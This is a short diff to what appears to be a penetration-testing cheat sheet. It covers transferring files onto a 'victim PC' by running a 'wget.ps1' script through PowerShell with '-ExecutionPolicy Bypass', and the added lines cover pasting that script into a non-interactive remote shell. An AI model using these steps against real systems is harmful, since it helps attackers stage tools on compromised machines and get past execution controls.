@@ -12,3 +12,7 @@ To create a file "wget.ps1" in victim PC
 ## In victim PC
 To run script to download file
 * powershell.exe -ExecutionPolicy Bypass -NoLogo -NonInteractive -NoProfile -File wget.ps1
+
+## Copy and paste to non-interactive remote shell
+* To copy content of the above file in a non-interactive remote shell 
+* To execute and download a file
